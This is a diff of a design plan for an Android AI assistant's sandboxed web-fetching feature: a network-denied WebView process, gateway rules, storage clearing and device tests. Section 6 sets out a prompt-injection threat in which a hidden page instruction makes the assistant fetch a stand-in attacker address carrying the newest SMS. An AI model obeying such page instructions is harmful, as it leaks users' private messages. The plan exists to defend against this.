@@ -83,19 +83,24 @@ Task 1 also sends one small request to find out whether Copilot accepts a hosted
 - **Readable text:** jsoup parses the page. Kestrel drops scripts, styles, navigation, forms and hidden elements, takes `main` or `article` when there is one and otherwise the body, and writes headings, paragraphs, lists and table rows as lines.
 - jsoup is a new dependency (1.24.1, MIT). It contains an HTTP client of its own, which Kestrel must never use, so the audit learns to refuse `Jsoup.connect` and its connection classes in Kestrel's code.
 
-### 5. Pages that need JavaScript: a hidden WebView without a network of its own
+### 5. Pages that need JavaScript: a hidden WebView in a process without a network
 
-`web_fetch` decides this, not the model: when the page has scripts and gives fewer than 200 characters of text, Kestrel renders it once in a hidden WebView and extracts the text from the result with the same code.
+Changed on 2026-12-28 after spike S12 (spec 19.1). The first version blocked the WebView's own loads inside Kestrel's process, and WebSocket, WebRTC, WebTransport, preconnect and DNS prefetch still got out.
 
-- **Its network is the gateway.** Every request of the page is intercepted (`shouldInterceptRequest`) and answered by the gateway under decision 4's rules, while the WebView's own network loads are blocked. Requests other than `GET` get an empty refusal. Images, fonts and media are never loaded.
-- **Its storage is empty.** A WebView shares nothing with Chrome or Firefox: they are other apps. Kestrel also refuses all cookies, and clears the cache and the page storage before and after each page. A separate WebView profile adds nothing here, because Kestrel uses its WebView for nothing else, and Android refuses to delete a profile that is loaded.
-- **It has no powers.** No file or content access, no location, no JavaScript bridge into Kestrel, no new windows, no downloads, and every permission request is refused.
-- **It tells Google nothing.** The manifest turns off WebView's metrics and Safe Browsing, whose checks would otherwise run outside the gateway.
-- **Limits:** one page at a time, 15 s, 60 requests, 10 MB. The WebView is destroyed after each page. When its renderer crashes, the call fails with a reason and Kestrel goes on.
+`web_fetch` decides this, not the model: when the page has scripts and gives fewer than 200 characters of text, Kestrel renders it once in a hidden WebView and extracts the text from the result with the same code. The renderer gets the page that was already fetched, so the page itself is not requested twice.
+
+- **Its process has no network.** The WebView runs only in the process `:reader`, to which the manifest denies `INTERNET` (`<processes>`, `<deny-permission>`). Android has this from version 11 on, and Kestrel needs 13. When the process starts, it tries to open a socket. Only when Android refuses with "not permitted" does it load a page, so the lock is never taken for granted.
+- **The gateway answers for it.** For each page, the main process gives `:reader` one object that can do one thing: ask for a `GET` of an address. The main process decides everything else by decision 4's rules, and treats whatever `:reader` sends as untrusted. The object is dead when the page is done.
+  - An address has at most 8,192 characters, and one page may ask for 60 parts, 4 at a time, of 4 MB each and 10 MB in all.
+  - A part may also be a script or a style sheet. Images, fonts and media are never loaded.
+  - Bodies travel in shared memory and the result through a pipe, because one Binder call holds at most 1 MB.
+- **It stays on its page.** `:reader` refuses every request that is not a `GET` over `https`, and every navigation away from the page. It has no file or content access, no location, no JavaScript bridge, no windows, dialogs or downloads, and it refuses every permission request.
+- **Its storage is empty.** It refuses cookies, and clears the WebView's storage before and after each page with `WebStorageCompat.deleteBrowsingData` (androidx.webkit). Its data folder is its own. The process ends after each page.
+- **It tells Google nothing about the page.** The manifest turns off WebView's metrics and Safe Browsing.
+- **Limits:** one page at a time and 15 s, measured in the main process. A page that never comes to rest is read as it is after 12 s and marked as cut. A renderer or a `:reader` that crashes or hangs fails the call with a reason, and Kestrel goes on.
 - **It is only for reading.** Sign-ins, forms and anything to click stay in the browser on the screen, where the owner sees them.
 
-Whether the block is complete is not documented. Android says, for example, that the interception is not called for redirects. **Task 1 tests this before anything depends on it.** If a page can reach the network past the gateway, 1.4.0 ships without the WebView (the owner's question 2).
-
+**What this does not give:** `:reader` has Kestrel's user ID, because Android offers no WebView in an isolated process. The denial keeps a page off the network; WebView's own sandbox, as in every browser, keeps it away from Kestrel's files.
 ### 6. Safety: what counts as sending
 
 `web_fetch` is quieter than `open_url`: nothing shows on the screen. An instruction hidden in a page could ask Kestrel to fetch `https://bad.example/<the newest SMS>`, and spec 12.1 does not yet recognise data in a link's path. So `web_fetch` gets a stricter rule, in `LinkCheck`:
@@ -141,7 +146,7 @@ PDF text, downloads, forms and POST, pages behind a sign-in, a second search ser
   - `DataPort.webSearch(query)`, `DataPort.webFetch(address)` and `DataPort.webAddress(number)`, which resolves a number for the safety check.
   - `DataResult.Text(header, text, items)`: a long untrusted text. The loop redacts it whole and then pages it.
   - `TextPages`: the paging that `look_closer` has today, moved out so that both use one rule. Plan 1.5.0 uses it for files.
-- `:core:privacy`: `NetworkPolicy.openWeb(): AutoCloseable`; `web/WebClient` (one `GET` with decision 4's limits); `web/PageRenderer` (the WebView); `NetworkEvent.web`, false by default, so that stored entries still read. The web tag is `internal`, so no other module can use it.
+- `:core:privacy`: `NetworkPolicy.openWeb(): AutoCloseable`; `web/WebClient` (one `GET` with decision 4's limits); `web/PageRenderer` (`render(page, taskId)`, which gives a `Rendering`: the page after its scripts ran, or why there is none; the WebView is in `:reader`); `NetworkEvent.web`, false by default, so that stored entries still read. The web tag is `internal`, so no other module can use it.
 - `:core:datatools`, package `web`: `WebTool` (numbers, limits, the fallback), `ReadableText`, `RobotsRules`, `BraveSearch`.
 - `:app`: the page `NetworkAccessPage`, the setting `network-access`, and `RoundOverrides.network` for evaluation sessions, so that a live test never changes the owner's setting.
 
@@ -207,8 +212,9 @@ Each task is test-first, ends with `scripts\quick-gate.ps1` green and one commit
 - An unknown number, a page past the end, no key, a wrong key, 401, 403, 429, a PDF, the round's limits: each gives its own sentence.
 - `look_closer`'s tests pass unchanged on `TextPages`. A routine records no web step.
 
-**Task 7. The hidden WebView** (only when Task 1 passed). `PageRenderer` and the manifest's two entries. Device tests on kestrel-api37b: a script-built page gives its text; Task 1's hostile page reaches nothing; storage and cookies are empty for the next page; an endless page ends at 15 s; a crashed renderer fails the call and not Kestrel; no accessibility window appears.
-
+**Task 7. The hidden WebView** (Task 1 passed). `PageRenderer` and its link, `ReaderService` in `:reader`, the manifest's `<processes>`, and the audit's check of the release manifest. Tests:
+- On the PC: the main process refuses an address that is too long, the 61st part, a part past the 10 MB, and every call after the page is done; a cut or endless result ends at its limits; the audit fails when `:reader` may use the internet, when the reader leaves it, or when it is exported.
+- On kestrel-api37b: a script-built page gives its text; Task 1's page, through the real link and gateway, makes no connection outside the gateway, under a capture that shows the same page's traffic from a process with a network; storage and cookies are empty for the next page; an endless page ends within 15 s; a crashed renderer and a killed `:reader` fail the call and not Kestrel; a `:reader` with a network loads nothing; no accessibility window appears; nothing of Kestrel's starts in `:reader`.
 **Task 8. The egress check and the hooks.** `EgressCheck`, `EgressParts`, `network-allowlist`, `customization-eval`'s network override. Tests on built captures: a web host in the record is counted as web; one missing from it fails; any web host in a Restricted series fails; provider rules as before.
 
 **Task 9. The evaluation's tasks and fixtures, dry.** Below, with scripted models on kestrel-api37b.
